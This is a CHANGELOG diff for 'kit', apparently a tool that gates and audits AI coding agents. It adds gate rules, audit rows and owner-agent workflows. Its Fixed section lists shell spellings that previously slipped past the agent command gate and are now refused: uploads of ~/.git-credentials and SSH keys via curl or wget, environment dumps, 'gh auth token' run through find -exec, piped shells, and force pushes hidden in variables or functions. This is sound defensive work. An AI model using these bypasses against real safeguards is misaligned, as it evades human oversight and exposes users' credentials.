@@ -1,5 +1,675 @@
 ## [Unreleased]
 
+## [7.12.0] - 2026-12-24
+
+### Added
+
+- **`kit adr new <title>` subcommand.** Scaffolds the next sequentially numbered `proposed` ADR file under `docs/adr/` (or `docs/decisions/`) with `parseAdr()`-compatible frontmatter and read-only mode protection.
+
+- An ADR can name its owner in frontmatter: `owner: keys`, `owner: [review, platform]` or `owner: person` (ADR-0014 step 2). In a repository with `contracts/areas.json`, `kit adr check` fails an accepted ADR that names no owner, or an owner that is neither an area key nor `person`. A repository without an area list is not asked. `kit adr list` prints the owner. kit's own 14 ADRs now name theirs.
+
+- **`fix-age` column in `kit security` advisories.** Enriches newly reported dependency advisories with best-effort OSV fix availability and age (`fix:14d`, `fix:no-fix`, or `fix:-` offline/air-gapped) via `src/advisory-fix-age.ts`.
+
+- **`kit agent-audit` reports the plugins a repository's committed Claude Code settings turn on.** A marketplace added under `extraKnownMarketplaces` and a plugin set to `true` under `enabledPlugins` in the shared `.claude/settings.json` (and a nested project's) give a warning that names each one and its source, since they apply to everyone who opens the repository. A plugin enabled from a marketplace the same file adds is the strongest form and a medium warning; the personal `.claude/settings.local.json` is not read, and neither are other harnesses' project plugin settings. Before, a repository that shipped such a file passed with "no issues".
+- **Grok Build in the rule ledger's "not covered" list**, since kit does not read its config.
+
+- `contracts/areas.json` places every source file under `src/` in one of the eight areas of ADR-0014 (keys, supply chain, agent gates, review, audit, memory, platform, command surface). A file's area is its exact entry, or else its longest matching prefix. `src/areas.test.ts` fails when a source file has no area, when an entry is listed twice or matches no file, and when an exact entry only repeats a prefix. The list is a protected path, so a person merges a change to it. Every area's owner is the person; nothing is delegated yet.
+
+- **Check attestation receipt v2 + Ed25519 mode + audit-chain append (`kit check`).** Extends `.kit-check-attestation.json` with `kit-check-attestation/v2` provenance (`repo`, `commit`, `results_digest`, optional scanner `version`/`db_id`) while keeping v1 receipts verifiable, supports `--attest=ed25519` (and `KIT_ATTEST_ED25519`) to select Ed25519 signing, and appends each `--attest` run to `.kit-audit.jsonl`.
+
+- **Kit can read GitHub branch rules with your existing GitHub CLI login.**
+  Set `KIT_GITHUB_CLI_REPO=owner/repo` for `kit check` or `kit gha-audit` to select one GitHub origin.
+  A declared Kit token takes precedence. Kit makes no requests in air-gap mode.
+
+- **`agent hooks disabled` row in `kit check`.** Fails (high) when a settings file turns every agent hook off, so kit's gates are wired but never run: Claude Code's `"disableAllHooks": true` in user (`~/.claude` or `$CLAUDE_CONFIG_DIR`), project, local or managed settings, and Gemini CLI's `"hooksConfig": { "enabled": false }` where kit's Gemini gate is wired. The highest-precedence file decides; the row names the file and leaves the fix (remove the key) to a person.
+
+- **Jupyter notebook `!pip` / `%pip` pin check (`kit security`).** Scans bounded `.ipynb` code cells for unpinned inline `!pip install`, `%pip install`, and `!python -m pip install` packages during `checkPinnedVersions` and reports them alongside `package.json` and `requirements.txt` pins.
+
+- **Static pnpm v12 GVS escape check (`GHSA-jg5c-8mvg-5wph`).** Flag `enable-global-virtual-store=true` paired with vulnerable `packageManager: pnpm@12.<10` and path-traversal package keys in `pnpm-lock.yaml` during `kit security`.
+
+- **kit's script commits and pushes a Codex repair, so Codex needs no network.** Codex edits files in
+  its own clone, inside its sandbox. The pull request worker then checks the result and pushes one
+  commit to the claimed branch, never by force and never to the default branch. Build, format, lint
+  and the nearest tests run in `codex sandbox`, because they run code that Codex wrote; the full test
+  suite and the scanners are left to CI, and the pull request comment names both. A change to a
+  protected path, a workflow, a hook or `package.json` goes to the owner. The sandbox is probed
+  before each repair, and a Codex whose sandbox does not hold claims nothing. Not on Windows.
+
+- **ADR-0010 three-outcome gate `ask` primitive (`src/gate-ask.ts`).** Implements deterministic `allow | ask | deny` resolution with native interactive harness envelopes (Claude Code, Copilot CLI, Antigravity), fail-closed `deny` fallback (`"no person can be asked here"`) wherever no ask channel exists or in headless/CI runs, tighten-only policy enforcement (`deny` can never be loosened to `ask`), SHA-256 command hashing, and `enforced_by` wiring in ADR-0010.
+
+- **Gate-aware `KIT_INSTRUCTION` rendering.** Drop the redundant `.env*` prohibition prose in `CLAUDE.md` when `.claude/settings.json` wires `kit gate-env`, keeping the full text in `AGENTS.md` and other ungated harnesses, with `checkAgentBlock` in sync.
+
+- **Project-configured `[policy].ask_commands` wiring in `kit gate-bash` (ADR-0010).** Allows `.kit.toml` to tighten allowed shell command prefixes to native harness `ask` on Claude Code, Copilot CLI, and Antigravity (downgrading to fail-closed `deny` on headless or unsupported harnesses), while keeping all existing deny rules non-loosenable and logging each ask decision's command SHA-256 hash to `.kit-audit.jsonl`.
+
+- **Gate bypass ledger.** `contracts/gate-bypass-ledger.tsv` lists every measured `gate-bash` bypass, its root-cause variants and allowed neighbours, each with its expected verdict (`refuse` or `pass`) and the assumptions that verdict rests on. `src/gate-bypass-ledger.test.ts` validates every row (a bypass may pass only under `declared-limit`, `open-gap:#<n>` or `by-design`) and replays each command through `decideBashGate`, reporting every mismatching row by id in one failure. A pull request that closes a gap flips its `open-gap` rows to `refuse` in the same change; the ledger is a protected path, so any other change to an expectation goes to the owner.
+
+- **Shadow-mode gate replay (`kit security`).** Replay historical Bash commands from `.kit-audit.jsonl` or agent hook transcripts through `decideBashGate` without executing them, reporting baseline vs candidate allow/block diffs (e.g. testing `untriaged_scripts = "deny"` or candidate deny patterns before enforcing).
+
+- **Zig fetch refusal and moving-ref script notes in `gate-bash`.** Refuse remote `zig fetch <url>` installs as foreign sources (fail-closed) and attach a moving-ref note when fetched GitHub scripts use `/main/`, `/master/`, `/HEAD/`, or `/refs/heads/…` instead of a pinned 40-char commit SHA.
+
+- **Local composite actions in `gha-audit`.** Follow `uses: ./…` local composite actions (`action.yml` / `action.yaml`, including nested local actions) and audit their steps for unpinned actions, unpinned installs, non-frozen lockfile installs, secret dumps/egress, and untrusted event expansions.
+
+- **HAR archive redaction and `*.har` gitignore hygiene.** Add `kit security redact-har <file.har>` (`src/har-redact.ts`) to strip auth headers, cookies, sensitive query/form parameters, and secret-shaped bodies from browser/mitmproxy captures, and require `*.har` in `checkGitignore`.
+
+- **Shared hardened git argument helper (`safeGitArgs` / `safeGitRefArgs`).** Centralize `core.fsmonitor=false`, `core.quotepath=off`, `log.showSignature=false`, `gpg.program=false`, `protocol.ext.allow=never`, `protocol.fd.allow=never`, and `--end-of-options` in `src/utils/git-args.ts` and adopt it in `post-pull-audit.ts`, `triage-clone-history.ts`, and `check-unpublished-commits.ts`.
+
+- **CloudFormation IaC discovery for Trivy config scans.** `findIacFiles` now detects YAML, JSON, and `.template` CloudFormation stacks declaring `AWSTemplateFormatVersion` (bounded head sniff) and maps them to `cloudformation:<path>` Trivy coverage keys so CloudFormation-only repos are scanned instead of skipped.
+
+- `kit insight wait [--json]` reports where agent sessions spend their time, from the memory index: the turns (a prompt you typed to the agent's last message before your next one), the agent's time and the time waiting on you, with the share, median and p90 wait, overall and per harness. Subagent sessions are left out. Rows indexed before kit#1650 may count text the harness injected as your prompts.
+
+- `kit consult <path>` and `kit consult --area <key>`, also the `kit_consult` MCP tool (ADR-0014 step 3): the area of `contracts/areas.json` that owns a file, its owner, its source files, the ADRs that bind it and the open ledger items that name one of its files. Read-only and zero-LLM; the ledger is opened read-only and never created. A repository without an area list gets an error.
+
+- **Per-client approval registry for remote `kit mcp` (`src/mcp-client-approval.ts`).** Adds fail-closed remote MCP client approval/revocation (`~/.kit/mcp-clients.json`, `0o600`) with optional per-client tool scoping via `kit mcp clients`, `kit mcp approve-client <id>`, and `kit mcp revoke-client <id>`.
+
+- **Route-inventory authz probes in `kit monkey-test`.** Wire `buildRouteInventory()` into `kit monkey-test plan` (auto-requiring auth roles on `admin`/`auth-flow` routes) and `kit monkey-test run` (bounded read-only unauthenticated HTTP probes on `admin` and `id-param` routes).
+
+- **OIDC trust-policy and GitLab CI OIDC/static-key checks.** Audit Terraform and CloudFormation `AssumeRoleWithWebIdentity` policies for missing or wildcard `:sub` claims and flag static cloud keys and pipeline-wide `default: id_tokens:` in `.gitlab-ci.yml`.
+
+- Heartbeat receipts for owner agents (ADR-0014 step 4). An area in `contracts/areas.json` can name an owner agent (`agent`: deputy, the date the person last confirmed it, and the most hours between heartbeats). `kit owner heartbeat <area>` records that the owner ran, `kit owner status` shows each owner, and the new `kit check` row `owner heartbeats` warns on a missing, old or future-dated heartbeat and on a confirmation older than 90 days. No area has an owner agent yet, so the row passes.
+
+- The first owner agent, for area 6 (memory and context), in shadow mode (ADR-0014 step 5). `.claude/agents/memory-owner.md` defines it; `scripts/owner-review.mjs` gives it each open pull request that changes the area, with no tools and the diff only as data, and records its verdict (approve, refuse or escalate) and a heartbeat. The workflow `owner-memory.yml` runs it once a day on the repository's own self-hosted runner, never on a pull request, with read-only permissions. The verdict changes nothing; the person merges.
+
+- **Data-residency allowlist `[policy] allowed_model_endpoints` (`kit agent-audit`).** Projects can declare approved HTTPS inference hosts or `.suffix` domains in `.kit.toml`; `kit agent-audit` accepts allowlisted HTTPS gateways and flags any configured endpoint outside the allowlist (without ever waiving cleartext HTTP).
+
+- **`kit pr-worker` schedules the pull request follow-up's worker on your computer.** The follow-up
+  queues repairs on GitHub, but the worker that makes them had to be scheduled by hand, and nobody
+  did. `kit pr-worker install codex agy` runs one worker per named agent every five minutes: a
+  launchd user agent on macOS, a systemd user timer or a crontab line on Linux, a Task Scheduler task
+  on Windows. A person at a terminal types the repository's name first, after kit has said what the
+  worker can do; `--dry-run` shows every file and command. Each worker has its own clone, which is
+  fast-forwarded before each run and refused when it is not a clean checkout of the default branch.
+  `install` wires kit's gates for the agent there. A run whose gates are not in force starts nothing and claims no repair, and `status` says why.
+  `status` shows the last run and its result, and `remove` takes the schedule away. The schedule
+  holds no token.
+
+- **`kit prove-fix` command.** Deterministically proves a bug fix by running added or modified regression tests on `HEAD` (must pass) and against a temporary detached worktree at `--base` (must fail), without mutating the working tree.
+
+- **`kit check` says so when too many finished pull requests wait for a person.** The new row
+  `finished pull requests waiting` warns when more than `[governance.agent] max_ready_prs` (default
+  8) open, non-draft pull requests have no conflict and every check green, neutral or skipped. It
+  lists them oldest first with their age. It is a warning only: nothing is refused. It uses the
+  GitHub login that the merge-rule row uses; when it cannot look, it is a skip that says why. No row
+  where nothing is open or the login cannot push. Found in kit-research
+  `software-singularity-vs-kit`.
+
+- `kit review compare` groups external reports for one commit and focus. It preserves evidence, limits and differences in severity without invoking a model.
+
+- **`kit review --pr-blockers` compact blocker view.** Projects `kit review` down to only failing/blocking findings (text or `--json`) so PR authors and CI logs see actionable merge blockers immediately without passing-check noise.
+
+- **`kit rig adjudicate` grader self-tests.** Run mandatory `oracle` (100% recall, 0 FP) and `nop` (0% recall, 0 FP) grader self-tests via `validateGrader` before any rig score is recorded.
+
+- **`kit hooks add scope-budget`: a pre-push hook that runs `kit scope --budget`, and a `kit scope` step in kit's CI templates.** `kit scope` (kit#1365) measured a branch's growth past its first commit, but nothing ran it. The hook fails a push over a `[review]` threshold in `.kit.toml` (`max_growth`, `max_new_files`, `max_test_share`, `flag_faked_calls`, `flag_test_oracle`) and names it; with no threshold set, or on a push of the default branch itself, `--budget` prints one line and passes, so installing it never blocks a project that has not chosen a number. Measured on the shape of kit-research `review-loop-scope-creep-vs-kit` (a 17-line change and one 107-line defensive "fix" round, 7.3× growth): with `max_growth = 2.0` the push is refused, without it the push goes through. The step is in `templates/github`, `templates/gitlab`, `templates/bitbucket` and the `kit ci --init gitlab|bitbucket` snippets. It reads git only, so it holds every person and agent that pushes; pausing a harness's review loop between pushes is not covered.
+
+- **`kit scope` reports a branch that loosens a check setting.** An agent can answer a red check by
+  switching it off; growth does not see that (a strict flag turned off and a duplication limit
+  raised moved a fixture from 7.4× to 7.6×). `kit scope` now compares, at the merge-base and the
+  head, `tsconfig.json` `strict`/`noImplicitAny`/`strictNullChecks` (through `extends`; the root
+  file and every changed `tsconfig*.json`), mypy `strict`/`disallow_untyped_defs`, pyright
+  `typeCheckingMode`, and `.kit.toml`: a `[standards.general]` limit raised or removed against
+  kit's default, a `[review]` limit raised or removed, `[standards] enforce` or a `[review]`
+  `flag_*` switch turned off. Each is printed as `Loosened? <file>: <setting> <before> → <after>`
+  (`--json`: `loosened`). Report only unless `[review] flag_loosened = true`, which exits 1; the
+  switch also counts as on when the branch itself removed or turned it off. Found in kit-research
+  `review-loop-scope-creep-vs-kit` (Innovation).
+
+- Report Semgrep reason evidence from an opt-in retained recheck with bounded worker cleanup.
+
+- **Runaway-loop breakers in `kit gate-limits`.** Add opt-in `max_repeated_calls` and `max_consecutive_denies` limits under `[governance.agent]` to stop identical tool-call retry loops and repeated PreToolUse gate denials.
+
+- **`kit standards` runs biome in a project that uses biome, instead of reporting eslint missing.**
+  kit ran eslint in every TypeScript project. In a project with a `biome.json` and no eslint config
+  the row read `eslint not installed`, a setup gap that `--enforce` failed, and biome never ran.
+  The per-language gate now runs what the project configures: `biome check --reporter=json`
+  (lint and formatting, each error and warning by file, line and rule) when `biome.json`,
+  `biome.jsonc` or `@biomejs/biome` in `package.json` is present, and eslint when an eslint config
+  is present or biome is not. Both configured, both run. biome is resolved from the project's
+  `node_modules/.bin`, mise or PATH and never installed or downloaded; `biome = false` under
+  `[standards.typescript]` switches it off (`src/standards-biome.ts`). Found by the kit-research
+  note `review-loop-scope-creep-vs-kit` (follow-up 2026-12-14, O2).
+
+- **`kit standards` reports dead code when knip or vulture is installed.** The per-language gate
+  had no row for unused code: a TypeScript fixture whose `names.ts` exports `unusedHelper`, imported
+  nowhere, and a Python fixture with an uncalled `unused_helper` both passed with no mention of
+  either. knip (TypeScript/JavaScript, `--reporter json`) and vulture (Python, 60% confidence and
+  up) are now specific linters next to eslint/tsc and ruff/mypy. kit runs them only when they are
+  in the project's `node_modules/.bin`, mise or PATH, and never installs or downloads them. Both
+  need a project config to be quiet, so they are optional: a missing tool is a `not checked` skip
+  row and their findings warn, and `--enforce` fails on neither. `knip = true` or `vulture = true`
+  under `[standards.typescript]` / `[standards.python]` makes the tool required (a missing tool is
+  a setup gap, new findings fail `--enforce`); `= false` switches it off
+  (`src/standards-dead-code.ts`). Found by the kit-research note `review-loop-scope-creep-vs-kit`
+  (follow-up 2026-12-14, O1).
+
+- **Linter/typechecker config weakening check in `kit standards`.** Inspects `git diff HEAD` on canonical linter and compiler configs (`eslint.config.*`, `.eslintrc*`, `.oxlintrc.json`, `biome.json`, `tsconfig*.json`, `ruff.toml`, `pyproject.toml`, `clippy.toml`, `.golangci.yml`) and flags rules turned off, TypeScript strictness flags lowered/removed, ignore lists expanded, or complexity/line thresholds relaxed.
+
+- **Optional `oxlint` specific gate in `kit standards`.** Automatically runs `oxlint --format json .` for TypeScript/JavaScript repositories that configure `.oxlintrc.json` / `oxlint.json`, depend on `oxlint`, or set `[standards.typescript] oxlint = true` (and can be opted out via `oxlint = false`).
+
+- **`kit standards` reads how strict the project's type checking is.** tsc and mypy run at the
+  strictness the project set, so `"strict": false` turned their findings into a pass and no row
+  said why. TypeScript and Python projects now get a `type strictness` row in the specific
+  dimension (also in `kit review`'s standards stage): it reads `tsconfig.json` `strict`,
+  `noImplicitAny` and `strictNullChecks` through `extends` inside the repository (JSONC allowed),
+  mypy's `strict` or `disallow_untyped_defs` from the file mypy reads first (`mypy.ini`,
+  `.mypy.ini`, `pyproject.toml`, `setup.cfg`), and pyright's `typeCheckingMode`. It passes when
+  strict, warns naming the file and setting when not (medium when a setting is turned off, low
+  when it is only unset), and never fails, `--enforce` included. `[standards.<lang>] strictness =
+  false` turns it off. Found in kit-research `review-loop-scope-creep-vs-kit`.
+
+- **CI 6- and 8-shard partition completeness tests (`src/test-shard.test.ts`).** Verifies that the 6-way Linux and 8-way Windows matrices partition every compiled root (`dist/`) and workspace (`packages/*/dist/`) test file exactly once, covers unmeasured new test files, missing/duplicate detection, fail-closed `ci-scope` behavior on bad inputs, and pins the Windows ACL authority test and `windows-native` aggregate job.
+
+- **`[tests] require_smoke = true` turns on the `smoke test present` row of `kit check`.** The row
+  existed in `src/check-tests.ts`, but no caller except a test set `requireSmoke`, so no command
+  could show it, while the header of `src/check-tests.ts` said no `.kit.toml` key configures the
+  check and an earlier CHANGELOG entry said the tests check looks for an `@smoke` spec. With the
+  key set, `kit check`, `kit review` and the MCP `kit_check` tool show the row: it warns when no
+  spec tagged `@smoke` is under `e2e/`, `tests/e2e/` or `smoke/`, and fails under
+  `--enforce-tests`. Unset, the row does not appear. kit reads the files and runs no test runner.
+  Found by the kit-research note `review-loop-scope-creep-vs-kit` (follow-up 2026-12-14, O4).
+
+- **`kit check` row `tracked binaries`, and `kit triage clone` warns on a committed executable.**
+  The row lists each tracked executable, compiled file or archive, found by its first bytes,
+  that `[[scan.binary_allow]]` in `.kit.toml` does not accept with its git blob id (so a changed
+  file is listed again). A reviewer cannot read a binary in a diff; the xz backdoor hid its payload
+  in committed test files. With ClamAV installed, up to 10 of them are scanned, and a hit fails the
+  row. `kit triage clone` warns on each tracked executable or compiled file and ignores the clone's
+  own `.kit.toml`.
+
+- **Tarball agent instruction scanning in `kit triage`.** Scan `AGENTS.md`, `CLAUDE.md`, `GEMINI.md`, `SKILL.md`, `llms.txt`, `llms-full.txt`, `.cursorrules`, `.clinerules`, and `copilot-instructions.md` inside npm tarballs with kit's deterministic instruction rules before installation.
+
+- **Published GitHub advisories and release state in `kit triage` repo checks.** Adds `skills/triage/scripts/repo_signals.py` (byte-verified via `TRIAGE_SCRIPTS`) to query published repository security advisories and warn when a repository has no stable GitHub release, recording `notchecked` honestly on API errors.
+
+- **`kit memory install --turn-end-needs` wires an opt-in Stop hook that asks each turn to end with
+  a `needs:` line.** The last non-empty line of the final assistant message must read
+  `needs: none|answer|review|decision`, optionally followed by ` — <what you need>` (` - ` works
+  too). When it is missing, `kit memory hook turn-end` answers Claude Code's and Codex's Stop hook
+  with a `block` decision, so the turn is sent back once; `stop_hook_active` then lets it stop, so
+  it never loops. kit checks the line's format with one regular expression and never judges what it
+  says. The message is read from `last_assistant_message`, else from the tail of the transcript. Any
+  error, unreadable payload or unreadable transcript allows the stop: this is a format nudge, not a
+  security gate. Without the flag nothing changes; `kit memory uninstall` removes the hook. Other
+  harnesses are not covered.
+
+- **`kit check` warns when pull request repairs wait for a worker that nobody runs.** The pull
+  request follow-up queues a repair as a bot comment, and a worker on a person's computer claims it.
+  When no worker is scheduled, nothing said so: on 2026-12-22 this repository had 196 requests and 0
+  claims in its newest 600 comments. The row `pull request repairs without a worker` counts, per
+  agent, the open pull requests whose request has had no claim for an hour or is marked overdue, and
+  says how to start the worker. It also names the alerts that no agent is assigned to, and the label
+  or branch prefix that assigns one. It warns and never fails, reads GitHub with the login of the
+  other GitHub rows, and appears only in a repository with `.github/actions/pr-follow-up`.
+
+### Changed
+
+- **ADR-0012 is accepted: an action that leaves the machine or the repository is a gated action.** It
+  gains class 6, moving value (sending a transaction, signing with a wallet, reading a wallet key), and
+  counts a mobile store submission as publishing and a production over-the-air update as a production
+  deploy. Accepting it changes no gate. Its list of what kit does not enforce now names every shape
+  measured open on 2026-12-21: wallets, store submissions, long-lived cloud keys, cloud owner grants,
+  writes to administrative web services, agent-to-agent rooms and connection-string hosts.
+
+- kit now runs bumblebee v0.2.0 (was v0.1.2). The release ships catalogs in schema 0.2.0 with more known compromises (among them MemTensor, tensorlake and more Mini Shai-Hulud waves). kit reads both record schemas 0.1.0 and 0.2.0, and a report that mixes them counts as incomplete. This replaces the v0.2.1 entry left behind when that bump was reverted: v0.2.1 is still inside its cooling period, and v0.2.0 is not.
+
+- `kit gha-audit`: the "default branch required reviews" row fails (high) instead of warning (low) when the token's identity can bypass the pull-request ruleset and the audit runs in a Claude Code or Codex session, because the agent running it holds that identity and can merge without the review. Outside an agent session it still warns (low).
+
+- The rules block `kit agent-config` writes now tells the agent "never write a secret value into `.env*` yourself". It said "never plaintext in `.env*`", which `kit secrets` contradicted, since that command writes `.env.local`. Run `kit agent-config` to refresh a block already in a project.
+
+- **An agent can no longer switch a project to production.** `gate-bash` refuses `kit env switch prod`
+  in every form it reads: with `--non-interactive`, `CI=1` or a piped answer, through `npx`, `node
+  dist/cli.js` or `~/.kit/bin/kit`, in a shell string, a script file or a variable. Without a terminal
+  the command asked and stopped, but those spellings skipped the question and the switch was made. A
+  write to `.kit/active-env.json` and the MCP tool `kit_run` are closed the same way. `dev` and
+  `staging` pass as before. The person switches in their own terminal.
+- **`KIT_NON_INTERACTIVE=1` is allowed before one program that is not kit**, such as `node --test`,
+  `node x.js` or `pytest`. It was refused everywhere. It is still refused before kit, a shell, `npm`,
+  `npx`, an unknown program, and with `export`.
+
+- `gate-bash` reads more of a script file, so it warns about fewer of them (593 instead of 911 of 1536 real scripts). It reads each value of a variable in a long script, `$(command -v git || true)`, and a script named by `D=$(dirname "$0"); . "$D/x.sh"`. A force push behind such a variable got only a notice before and is now refused. No notice is given for a file renamed beside itself, for a copy whose target has only known values, or for `source` of an absent file outside the project when nothing before it can have made it.
+
+- The memory owner workflow (`owner-memory.yml`) runs on a GitHub-hosted runner instead of a self-hosted one. kit is public: once any self-hosted runner is registered to it, a pull request from a fork can add its own workflow that runs on that machine. The Claude CLI is pinned to 2.1.339 and installed with scripts off; its one postinstall step runs by name.
+
+- The `owner heartbeats` row of `kit check` checks heartbeats only on a machine where an owner agent runs (`.kit/owners/` exists). Elsewhere it checks the person's confirmation date.
+
+- **The read-only dispatch matrix now names the command that lost its refusal record, with its stderr.**
+  It used to compare the whole audit log once, at the end. When Windows shard 7/8 lost
+  `agent-config`'s `read-only-mode-refusal` record, the child had printed
+  `[kit] audit-log append failed: <cause>` and the matrix threw that away. Each command is now
+  checked on its own (the log must gain exactly one record for its operation), and a miss reports
+  the command, its exit code, its wall time and the tail of its stderr.
+
+- The review gate (the App and `kit review gate`) approves a pull request that repairs a red default branch instead of holding it for a person: every check on its head is green, the head is not behind main, and each check that is red on main ran and succeeded on it, so the merge produces a green main. A skipped run does not count, a head that is behind main is still held, and protected paths, wide modules and the size limit still go to the owner. Before, the fix for a red main waited for a person only because main was red.
+
+- **Scanner pins moved to the newest releases outside the 14-day cooling period** by the
+  weekly upstream watch on 2026-12-21 (`node scripts/upstream-watch.mjs --apply`); each publish
+  time is the feed's own, recorded in `contracts/upstream-pin-published.json`:
+  - hadolint 2.15.1 → 2.16.1 (GitHub release, published 2026-12-07T12:58:46Z)
+  - semgrep 1.187.0 → 1.188.0 (PyPI, published 2026-12-02T23:44:28.903877Z)
+
+- **kit's own CI runs Snyk every night instead of on each pull request.** It is a job of its own, and a
+  failed nightly run opens the `nightly-security` issue. It needs the repository secret `SNYK_TOKEN`; without
+  it the job scans nothing and says so.
+
+### Fixed
+
+- Add source evidence to agent MCP findings and omit credentials, paths, and query values from MCP address summaries.
+
+- **`kit agent-config` denies Claude Code reads of `~/.azure` and `~/.kube/config`.** `gate-bash` already refused printing the Azure CLI token cache and the kube config (`src/home-credential-stores.ts`), but the `Read(...)` deny rules and `sandbox.filesystem.denyRead` that `kit agent-config` writes covered only `~/.ssh`, `~/.aws`, `~/.gnupg` and `~/.config/gcloud`, so the Read tool could still open them. They now also hold `Read(~/.azure/**)` and `Read(~/.kube/config)` (the file only: `~/.kube/cache` stays readable), in the project `.claude/settings.json` and with `--user` in `~/.claude/settings.json`; a test holds the two lists in step. An existing install gets them by running `kit agent-config` again, which appends the two and keeps the rest. Until then, the `deny rule liveness` row of `kit check` warns (medium) that kit added two rules after `kit agent-config` last ran there, and names the command; a rule removed after a run that wrote it still fails.
+
+- Add source lines for Claude Code endpoint and preload findings. Process environment findings show the rule and variable.
+
+- Report which Claude Code settings and subagent tool lists supply the grants in agent-audit findings.
+
+- Add source evidence to agent hook findings. Mark configured hook scripts outside the project as unverified.
+
+- **Kit keeps browser examples in user skills visible without blocking an unrelated project.**
+  Kit reports a warning for a WebView2 port example, a Web Storage label or a URL that takes a token from a variable.
+  One unexplained match still fails the check. Kit retains every source location and masks the same values as before.
+- **Kit checks the path and contents of its own triage skill.**
+  The audit exempts only a file at its installed path with the same bytes as the packaged file.
+  Kit no longer hashes every user file to identify its own copy.
+
+- **The "default branch required reviews" row reads every spelling of a Claude Approvals rule.** A
+  policy that wrote `"claude": "approves"` with a quoted key, or put the value on the next line, let
+  Claude give the one required approval while the row passed.
+
+- **The built-in protected paths of the review gate include `contracts/areas.json`.** The rule file
+  in the repository already did, so a repository without that file got a shorter list.
+
+- The bumblebee catalog-age warning no longer fails CI while every newer bumblebee release is still inside the cooling period that forbids pinning it. From 2026-12-17 the v0.1.2 catalogs were 181 days old, `KIT_BUMBLEBEE_REQUIRED=1` made the warning fatal, and v0.2.1 could not be pinned until 2026-12-23, so every pull request was red with no allowed fix. `scripts/run-supply-chain-check.mjs` now holds that one warning (`src/bumblebee-cooling-hold.ts`) and prints when the hold ends; once the oldest newer release has cooled, the warning fails again. A finding, an unscanned tree, or a release list it cannot read is never held.
+
+- **`kit pr-worker status` says why a run failed.** It showed only the exit code.
+
+- **Kit keeps TruffleHog findings from commit messages without assigning them a false file location.**
+  Kit reports the detector and commit when a positive line number has no file. Verified credentials still fail the check.
+
+- **The cooling-period waiver for a security fix now fires for pip.** `kit triage pip` read an
+  advisory's fixed version only from OSV `SEMVER` ranges and matched the package name exactly, but
+  OSV files PyPI advisories under `ECOSYSTEM` ranges and may spell the name differently
+  (`Example_Pkg` for `example-pkg`). So the first release that fixes an advisory stayed held with
+  "<id> names no fixed version" instead of "cooling: waived … source: OSV". The waiver now reads
+  `SEMVER` and `ECOSYSTEM` ranges and compares PyPI names as PEP 503 normalises them, through one
+  shared reading (`src/osv-first-fixed.ts`) that the scanner-pin waiver already followed and now
+  uses too. `GIT` ranges and fixes that are not a plain `x.y.z` still name no fixed version. The
+  advisory lines of `kit triage gem` gain the fixed version too, since RubyGems also uses
+  `ECOSYSTEM` ranges.
+
+- **The crypto inventory lists post-quantum algorithms.** `kit check` and `kit sbom --cbom` did not
+  name ML-KEM, ML-DSA or SLH-DSA, so a project that had begun to move did not show it, and Java's
+  `Signature.getInstance("ML-DSA")` was listed as quantum-vulnerable DSA.
+- `crypto.createDiffieHellmanGroup("modp2")`, a 1024-bit group, is listed as broken, as
+  `getDiffieHellman("modp2")` already was.
+
+- Identify the device ID override by variable name without reporting its value or the memory store path.
+
+- Cite the observed FileVault or BitLocker status and distinguish disabled BitLocker protection from a fully decrypted volume.
+
+- **`kit gate-egress` no longer reads a redirection as a git remote.** `git pull -q --ff-only 2>&1` was split at the `&` of `2>&1`, `2>` became a remote that git could not resolve, and the gate refused the pull as an unknown host. A redirection (`2>&1`, `> out.txt`, `2>/dev/null`, `&> log`) and its target are now removed before the command is split, but only outside quotes, at the start of a word and with a plain target. Anything else stays, so a remote that git cannot resolve is still refused.
+
+- **`kit gate-bash` reads a command that stands in a variable, and refuses one it cannot read.**
+  `X="git push --force"; $X`, `F=--force; git push $F` and `t(){ "$@"; }; t git push --force`
+  passed. Values the command itself sets are now written in and go through every check. Where the
+  value comes from elsewhere, a typed command kit cannot read is refused: `eval "$X"`,
+  `bash -c "$X"`, `eval "$(cat x)"`, `echo "$X" | sh`, `$CMD a`. A path that names its program
+  (`"$HOME/bin/x"`), `$PYTHON x.py`, `eval "$(ssh-agent -s)"` and `sh "$F"` still pass.
+
+- **`kit gate-bash` reads the commands inside `case`, `if`, loops, `coproc` and `( … )`.**
+  `case x in x) git push --force;; esac` and `coproc git push --force` passed, and so did
+  `curl … | sh` and `git commit --no-verify` after `if`, `then`, `do`, `!` and `(`. Every check now
+  sees the command as if it stood on its own. A `case` pattern (`vercel)`) is not read as a command,
+  and `echo case x in` and `git log --grep do` stay ordinary words.
+
+- `gate-bash` refuses a credential store sent as a request body or upload, as it already refused
+  an env file: `curl -T ~/.git-credentials`, `curl -d @$HOME/.git-credentials`,
+  `wget --post-file ~/.git-credentials`, `curl -F f=@~/.config/gh/hosts.yml`, `~/.netrc`, and SSH
+  private keys (`~/.ssh/id_*`, not `.pub`). `cat ~/.git-credentials` was refused, but these passed
+  with exit 0 (kit-research `forge-datalog-runtime-monitor-vs-kit`).
+
+- **`gate-bash` reads a literal piped into a shell as a command.** `echo '<cmd>' | bash`, `printf '<cmd>\n' | sh` and `echo '<cmd>' | xargs -0 sh -c` passed where `bash <<< '<cmd>'` was refused; the piped `echo`/`printf` text now goes through every check a here-string's operand does (kit-research `owasp-personal-agents-adversa-deny-wrap-vs-kit`).
+
+- `gate-bash` no longer refuses `[[ -n "$a" && "$a" == x ]]` or `(( $n < 3 ))` as a command that a variable holds, or a function that only prints its arguments because another function runs its own.
+- `gate-bash` no longer refuses a search of a process's environment that prints nothing (`tr '\0' '\n' < /proc/7/environ | grep -q TOKEN`, `head -c1 /proc/7/environ >/dev/null`).
+- `gate-bash` now refuses these force pushes, which passed: a loop variable copied before it runs (`for c in …; do x="$c"; $x; done`), a function call in backticks or behind an empty `$(…)`, `f(){ $1 push --force; }; f git`, and `f(){ nohup "$@" & }`.
+- `gate-bash` now refuses `echo "$(< /proc/1/environ)"`, which prints the environment.
+
+- `kit gate-bash` reads the command a `find` action runs. `find … -exec`, `-execdir`, `-ok` and `-okdir` run the words up to `;` (or `{} +`), so `find . -maxdepth 0 -exec git push --force origin main \;` and `find . -exec gh auth token \;` passed with exit 0. Each carried command is now gated as if typed on its own, also behind wrappers, `sh -c`, `$(…)` and a nested `find`; `find . -exec ls {} \;` still passes.
+
+- **`gate-bash` refuses two more ways past the git hooks and onto the default branch.**
+  `git commit -anm'feat: x'` skipped the hooks unseen, because the text glued to `-m` hid the `-n`.
+  `git push origin :` and `git push origin 'refs/heads/*'` update every matching branch, `main`
+  included.
+- `git commit --message --no-verify` and `git push -o --no-verify` pass: there `--no-verify` is the
+  value of the option before it.
+
